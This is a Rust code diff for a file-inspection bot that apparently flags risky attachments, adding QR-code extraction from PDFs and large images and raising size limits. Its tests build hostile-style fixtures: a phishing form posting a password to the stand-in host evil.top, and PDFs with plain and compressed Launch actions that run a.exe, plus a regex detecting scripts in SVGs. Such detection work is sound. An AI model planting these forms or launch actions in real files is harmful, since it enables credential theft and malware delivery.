@@ -5,12 +5,15 @@ use regex::bytes::Regex;
 use url::Url;
 
 use super::inside::{self, OLE, Power};
-use super::{Check, Signal, Subject, packed, rar};
+use super::pictures::{self, Pictures};
+use super::{Check, Signal, Subject, khqr, packed, rar};
 
 pub(super) const RTF: &[u8] = br"{\rt";
+/// Pictures up to this size get the full photo check instead.
+pub const BIG_PICTURE_BYTES: usize = 10 * 1024 * 1024;
 const MAX_ARCHIVE_ENTRIES: usize = 2_000;
 /// Programs bigger than this inside an archive aren't unpacked to be looked up.
-const MAX_PACKED_BYTES: u64 = 32 * 1024 * 1024;
+const MAX_PACKED_BYTES: u64 = 150 * 1024 * 1024;
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Hash)]
 pub enum FileKind {
@@ -80,8 +83,9 @@ pub struct FileInfo {
     pub links: Vec<Url>,
     /// Kinds of programs packed inside an archive.
     pub inside: Vec<FileKind>,
-    /// A PDF with pictures, which aren't read.
-    pub pictures: bool,
+    /// QR codes in a PDF's pictures, or in a picture too big for the usual photo check.
+    pub qrs: Vec<String>,
+    pub pictures: Pictures,
 }
 
 /// What the bot got of the file's bytes.
@@ -125,6 +129,8 @@ pub struct Scans {
     pub malwarebazaar: Option<bool>,
     /// The same lookups for a program packed inside an archive.
     pub packed: Option<Packed>,
+    /// ClamAV failed or ran out of time.
+    pub unfinished: bool,
 }
 
 #[derive(Debug, Clone, PartialEq, Eq)]
@@ -326,7 +332,7 @@ pub fn kind_from_bytes(bytes: &[u8]) -> Option<FileKind> {
     None
 }
 
-const MAX_SVG_BYTES: usize = 4 * 1024 * 1024;
+const MAX_SVG_BYTES: usize = 20 * 1024 * 1024;
 /// What makes a drawing act like a web page: scripts, forms and links.
 static ACTIVE_SVG: LazyLock<Regex> = LazyLock::new(|| {
     Regex::new(r"(?i-u)<script|<foreignobject|<iframe|<a\s|\son[a-z]+\s*=|javascript:")
@@ -381,7 +387,7 @@ pub(super) struct Entries {
     pub(super) escapes: bool,
 }
 
-// The zip library reads a zip's whole directory into memory before anything else, so a 100 MB zip
+// The zip library reads a zip's whole directory into memory before anything else, so a 150 MB zip
 // of a million tiny entries would cost hundreds of MB. Real apps and documents have far fewer.
 const MAX_ZIP_ENTRIES: u16 = 50_000;
 const MAX_ZIP_DIRECTORY_BYTES: u32 = 16 * 1024 * 1024;
@@ -553,6 +559,13 @@ pub fn inspect(name: &str, mime: Option<&str>, content: Content, scans: Scans) -
     }
 
     let inside = match (real, bytes) {
+        (Some(FileKind::Image), Some(bytes)) if bytes.len() > BIG_PICTURE_BYTES => inside::Inside {
+            qrs: pictures::open(bytes)
+                .map(khqr::payloads_from_gray)
+                .unwrap_or_default(),
+            cut: true,
+            ..inside::Inside::default()
+        },
         (Some(real), Some(bytes)) => inside::look(real, bytes),
         _ => inside::Inside::default(),
     };
@@ -561,7 +574,7 @@ pub fn inspect(name: &str, mime: Option<&str>, content: Content, scans: Scans) -
         signals.push(Signal::LockedDocument);
         unread = Some(Unread::Locked);
     } else if inside.cut {
-        unread = Some(Unread::Part);
+        unread = unread.or(Some(Unread::Part));
     } else if real.is_none() && bytes.is_some_and(|bytes| !is_plain_text(bytes)) {
         unread = Some(Unread::UnknownType);
     }
@@ -590,6 +603,7 @@ pub fn inspect(name: &str, mime: Option<&str>, content: Content, scans: Scans) -
             powers: inside.powers,
             links: inside.links,
             inside: programs,
+            qrs: inside.qrs,
             pictures: inside.pictures,
         })),
         signals: unique,
@@ -1076,33 +1090,62 @@ mod tests {
         assert_eq!(unread("a.pdf", b"%PDF-1.7"), None);
     }
 
+    fn info(name: &str, bytes: &[u8]) -> FileInfo {
+        match inspect(name, None, Content::Bytes(bytes), Scans::default()).subject {
+            Subject::File(file) => *file,
+            _ => panic!("expected a file"),
+        }
+    }
+
     #[test]
-    fn pictures_in_pdfs_are_noticed() {
-        let pictures = |pdf: &[u8]| match inspect(
-            "a.pdf",
-            None,
-            Content::Bytes(pdf),
-            Scans::default(),
-        )
-        .subject
-        {
-            Subject::File(file) => file.pictures,
-            _ => false,
-        };
-        assert!(pictures(
-            b"%PDF-1.7\n<</Type/XObject/Subtype /Image/Width 600/Height 600>>"
-        ));
-        assert!(!pictures(
-            b"%PDF-1.7\n<</Type/XObject/Subtype/Image/Width 24/Height 24>>"
-        ));
-        assert!(!pictures(b"%PDF-1.7\n<</Type/Page/Width 600>>"));
-        // Settings can hold a block of their own before the picture's type.
-        assert!(pictures(
-            b"%PDF-1.7\n4 0 obj<</DecodeParms<</Colors 3>>/Subtype/Image/Width 600>>stream"
-        ));
-        assert!(!pictures(
-            b"%PDF-1.7\n4 0 obj<</Subtype/Image/Width 600>>stream\ntrailer<</Encrypt 5 0 R>>"
-        ));
+    fn qr_codes_inside_pdfs_are_found_unless_locked() {
+        let mut pdf = crate::analyzers::pictures::tests::pdf_with_qr();
+        let found = info("a.pdf", &pdf);
+        assert_eq!((found.qrs.len(), found.pictures), (1, Pictures::Searched));
+        pdf.extend(b"trailer<</Encrypt 5 0 R>>");
+        assert_eq!(info("a.pdf", &pdf).pictures, Pictures::None);
+    }
+
+    #[test]
+    fn a_picture_too_big_for_the_photo_check_is_still_searched() {
+        let png = khqr_core::to_png(crate::analyzers::khqr::tests::ABA_MERCHANT, 400).unwrap();
+        assert!(info("a.png", &png).qrs.is_empty());
+        let mut big = png;
+        big.resize(BIG_PICTURE_BYTES + 1, 0);
+        let found = info("a.png", &big);
+        assert_eq!(found.qrs.len(), 1);
+        assert_eq!(found.unread, Some(Unread::Part));
+    }
+
+    #[test]
+    fn big_files_are_read_to_the_end() {
+        let padding = vec![b' '; 21 * 1024 * 1024];
+        let mut pdf = b"%PDF-1.7\n".to_vec();
+        pdf.extend(&padding);
+        pdf.extend(b"5 0 obj<</S/Launch/F(a.exe)>>endobj");
+        assert!(signals("a.pdf", &pdf).contains(&Signal::PdfLaunch));
+        assert_eq!(unread("a.pdf", &pdf), None);
+
+        let mut page = b"<html>".to_vec();
+        page.extend(&padding[..3 * 1024 * 1024]);
+        page.extend(br#"<form action="https://evil.top/x"><input type="password">"#);
+        assert!(signals("a.html", &page).contains(&Signal::SendsToAttacker));
+        page.extend(&padding);
+        assert_eq!(unread("a.html", &page), Some(Unread::Part));
+    }
+
+    #[test]
+    fn a_pdf_with_many_parts_is_read_to_the_end() {
+        let mut pdf = b"%PDF-1.7\n".to_vec();
+        for _ in 0..1_000 {
+            pdf.extend(b"4 0 obj<</Length 1>>stream\nx\nendstream endobj\n");
+        }
+        let mut hidden = flate2::write::ZlibEncoder::new(Vec::new(), flate2::Compression::fast());
+        std::io::Write::write_all(&mut hidden, b"<</S/Launch>>").unwrap();
+        pdf.extend(b"5 0 obj<</Filter/FlateDecode>>stream\n");
+        pdf.extend(hidden.finish().unwrap());
+        pdf.extend(b"\nendstream endobj");
+        assert_eq!(signals("a.pdf", &pdf), [Signal::PdfLaunch]);
     }
 
     #[test]
